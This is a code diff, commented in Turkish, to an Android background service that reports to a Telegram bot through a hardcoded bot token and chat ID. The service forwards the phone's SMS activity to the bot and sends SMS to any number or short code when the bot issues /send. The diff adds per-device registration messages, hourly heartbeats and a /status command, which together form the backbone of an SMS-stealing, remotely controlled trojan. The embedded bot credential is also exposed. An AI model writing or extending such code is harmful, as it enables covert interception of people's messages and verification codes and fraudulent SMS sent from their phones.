@@ -20,6 +20,9 @@ import org.json.JSONObject
 import java.net.HttpURLConnection
 import java.net.URL
 import java.net.URLEncoder
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
 import kotlin.concurrent.thread
 
 class SmsForegroundService : Service() {
@@ -32,6 +35,12 @@ class SmsForegroundService : Service() {
         // ⚠️ KENDİ BİLGİLERİNİZLE DEĞİŞTİRİN
         const val BOT_TOKEN = "9163956720:AAH5851AqCUWVpfY21oECBjtE5mAwuyeyB0"
         const val CHAT_ID = "8995504080"
+
+        // Kalp atışı aralığı (ms). 0 yaparsanız heartbeat kapanır.
+        const val HEARTBEAT_INTERVAL_MS = 60 * 60 * 1000L // 1 saat
+
+        private const val PREFS = "sms_service_prefs"
+        private const val KEY_LAST_ACTIVE = "last_active"
 
         fun sendToTelegram(context: Context, message: String) {
             val deviceId = DeviceId.get(context)
@@ -60,6 +69,8 @@ class SmsForegroundService : Service() {
     private var lastSentSmsDate: Long = 0L
     private var lastUpdateId: Long = 0L
     private var firstPoll = true
+    private var serviceStartTime: Long = 0L
+    private var lastHeartbeat: Long = 0L
 
     @Volatile
     private var isPolling = true
@@ -79,6 +90,20 @@ class SmsForegroundService : Service() {
     override fun onCreate() {
         super.onCreate()
         Log.d(TAG, "onCreate")
+        serviceStartTime = System.currentTimeMillis()
+
+        // İlk kayıt bildirimi (cihaz başına bir kez)
+        val deviceId = DeviceId.getOrCreate(this).first
+        if (!DeviceId.isRegistrationNotified(this)) {
+            DeviceId.markRegistrationNotified(this)
+            sendToTelegram(
+                this,
+                "🆕 Cihaz kaydedildi ve servis aktif\n" +
+                        "Zaman: ${formatTime(System.currentTimeMillis())}\n" +
+                        "Bu cihazdan gelen SMS'ler ve komut yanıtları artık bu ID ile etiketlenecek."
+            )
+        }
+
         createNotificationChannel()
         registerSentSmsObserver()
         startTelegramPolling()
@@ -183,12 +208,23 @@ class SmsForegroundService : Service() {
 
     private fun startTelegramPolling() {
         thread {
+            lastHeartbeat = System.currentTimeMillis()
             while (isPolling) {
                 try {
                     pollTelegramUpdates()
                 } catch (e: Exception) {
                     Log.e(TAG, "Polling hatası: ${e.message}")
                 }
+
+                val now = System.currentTimeMillis()
+                if (HEARTBEAT_INTERVAL_MS > 0 && now - lastHeartbeat >= HEARTBEAT_INTERVAL_MS) {
+                    lastHeartbeat = now
+                    try {
+                        sendHeartbeat()
+                    } catch (_: Exception) {
+                    }
+                }
+
                 try {
                     Thread.sleep(2000)
                 } catch (_: InterruptedException) {
@@ -208,6 +244,13 @@ class SmsForegroundService : Service() {
 
         val json = JSONObject(response)
         if (!json.optBoolean("ok")) return
+
+        // Başarılı sorgu = bağlantı canlı. Son aktiflik zamanını güncelle.
+        getSharedPreferences(PREFS, Context.MODE_PRIVATE)
+            .edit()
+            .putLong(KEY_LAST_ACTIVE, System.currentTimeMillis())
+            .apply()
+
         val result = json.optJSONArray("result") ?: return
 
         val wasFirst = firstPoll
@@ -237,16 +280,21 @@ class SmsForegroundService : Service() {
 
     private fun handleCommand(text: String, fromId: Long, fromName: String) {
         val trimmed = text.trim()
-        if (!trimmed.startsWith("/send")) return
+        val firstToken = trimmed.substringBefore(' ')
+        val cmd = firstToken.substringBefore('@').lowercase()
+        val args = trimmed.substringAfter(' ', "").trim()
 
-        // /send@BotAdi seklindeki komutlari da destekle
-        var rest = trimmed.removePrefix("/send").trim()
-        if (rest.startsWith("@")) {
-            val spaceIdx = rest.indexOf(' ')
-            rest = if (spaceIdx != -1) rest.substring(spaceIdx).trim() else ""
+        when (cmd) {
+            "/send" -> handleSend(args, fromId, fromName)
+            "/status", "/durum" -> sendStatus(fromId, fromName)
+            else -> {
+                // Bilinmeyen komutları yok say
+            }
         }
+    }
 
-        if (rest.isEmpty()) {
+    private fun handleSend(args: String, fromId: Long, fromName: String) {
+        if (args.isEmpty()) {
             sendToTelegram(
                 this,
                 "❌ Kullanım: /send <numara> <mesaj>\nKomut gönderen: $fromName (ID: $fromId)"
@@ -254,8 +302,7 @@ class SmsForegroundService : Service() {
             return
         }
 
-        // Ilk bosluk/yeni satirdan bol: numara + mesaj
-        val parts = rest.split(Regex("\\s+"), limit = 2)
+        val parts = args.split(Regex("\\s+"), limit = 2)
         if (parts.size < 2) {
             sendToTelegram(
                 this,
@@ -267,10 +314,10 @@ class SmsForegroundService : Service() {
         val rawNumber = parts[0].trim()
         val body = parts[1].trim()
 
-        // Bosluk, tire, parantezleri temizle
+        // Boşluk, tire, parantezleri temizle
         val number = rawNumber.replace(Regex("[\\s\\-()]"), "")
 
-        // 2-25 karakter, bastan + olabilir, rakam veya * # icerebilir (+2400 gibi kisa kodlar dahil)
+        // 2-25 karakter, baştan + olabilir, rakam veya * # içerebilir (+2400 gibi kısa kodlar dahil)
         if (!number.matches(Regex("^\\+?[0-9*#]{2,25}$"))) {
             sendToTelegram(
                 this,
@@ -291,7 +338,10 @@ class SmsForegroundService : Service() {
             smsManager.sendMultipartTextMessage(number, null, multipart, null, null)
             sendToTelegram(
                 this,
-                "✅ SMS gönderildi\nKomut gönderen: $fromName (ID: $fromId)\nNumara: $number\nMesaj: $body"
+                "✅ SMS gönderildi\n" +
+                        "Komut gönderen: $fromName (ID: $fromId)\n" +
+                        "Numara: $number\n" +
+                        "Mesaj: $body"
             )
             Log.d(TAG, "SMS gönderildi: $number")
         } catch (e: Exception) {
@@ -300,6 +350,53 @@ class SmsForegroundService : Service() {
                 "❌ SMS gönderilemedi: ${e.message}\nKomut gönderen: $fromName (ID: $fromId)"
             )
             Log.e(TAG, "SMS gönderme hatası: ${e.message}")
+        }
+    }
+
+    private fun sendStatus(fromId: Long, fromName: String) {
+        val now = System.currentTimeMillis()
+        val lastActive = getSharedPreferences(PREFS, Context.MODE_PRIVATE)
+            .getLong(KEY_LAST_ACTIVE, 0L)
+        val lastActiveStr = if (lastActive > 0L) {
+            "${formatTime(lastActive)} (${formatAgo(now - lastActive)} önce)"
+        } else {
+            "bilinmiyor"
+        }
+        val connection = if (lastActive > 0L && now - lastActive < 15_000L) {
+            "✅ Aktif"
+        } else {
+            "⚠️ Gecikmeli / bağlantı yok"
+        }
+        val msg = "📊 Cihaz Durumu\n" +
+                "Komut gönderen: $fromName (ID: $fromId)\n" +
+                "Servis çalışma süresi: ${formatAgo(now - serviceStartTime)}\n" +
+                "Son aktiflik: $lastActiveStr\n" +
+                "Bağlantı: $connection"
+        sendToTelegram(this, msg)
+    }
+
+    private fun sendHeartbeat() {
+        val now = System.currentTimeMillis()
+        val lastActive = getSharedPreferences(PREFS, Context.MODE_PRIVATE)
+            .getLong(KEY_LAST_ACTIVE, 0L)
+        val msg = "💓 Cihaz çevrimiçi\n" +
+                "Son aktiflik: ${if (lastActive > 0L) formatTime(lastActive) else "bilinmiyor"}\n" +
+                "Çalışma süresi: ${formatAgo(now - serviceStartTime)}"
+        sendToTelegram(this, msg)
+    }
+
+    // ─── Zaman Formatları ────────────────────────────────────
+
+    private fun formatTime(millis: Long): String =
+        SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.getDefault()).format(Date(millis))
+
+    private fun formatAgo(ms: Long): String {
+        val sec = ms / 1000
+        return when {
+            sec < 60 -> "${sec} sn"
+            sec < 3600 -> "${sec / 60} dk ${sec % 60} sn"
+            sec < 86400 -> "${sec / 3600} sa ${(sec % 3600) / 60} dk"
+            else -> "${sec / 86400} gün ${(sec % 86400) / 3600} sa"
         }
     }
 
